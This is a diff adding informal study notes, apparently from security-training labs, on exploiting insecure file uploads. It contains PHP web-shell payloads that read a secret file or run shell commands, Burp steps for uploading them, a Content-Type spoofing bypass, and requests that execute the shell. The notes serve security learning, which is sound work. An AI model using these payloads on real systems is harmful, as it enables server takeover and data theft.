@@ -1,0 +1,26 @@
+GET /files/avatars/exploit.php HTTP/1.1
+POST:
+Repeater > Upload file
+Post php payload
+filename.php
+delete content type tartalom:
+write > <?php echo file_get_contents('/home/carlos/secret'); ?>
+
+
+GET:
+Repeater > Show file
+Change GET filename.php > SEND
+
+Multiple content type:
+ POST request with the content type application/x-www-form-urlencoded. This is fine for sending simple text like your name or address
+However, it isn't suitable for sending large amounts of binary data, such as an entire image file or a PDF document. In this case, the content type multipart/form-data is preferred. 
+Content-Type: multipart/form-data; boundary=---------------------------012345678901234567890123456
+
+    ---------------------------012345678901234567890123456
+    Content-Disposition: form-data; name="image"; filename="example.jpg"
+    Content-Type: image/jpeg
+Make a shell.php > <?php echo file_get_contents('/home/carlos/secret'); ?> OR <?php system($GET['cmd']); ?> save it
+UPLOAD this file --> THis filetype not allowed, go to REPEATER -> change content-type image/jpeg and SEND 
+Go back to the account, open the image, browser shell > add > /shell.php?cmd=ls
+OR GET type in BURP
+GET /files/avatars/shell.php?cmd=cat+/home/carlos/secret HTTP/2 ---> Response: code
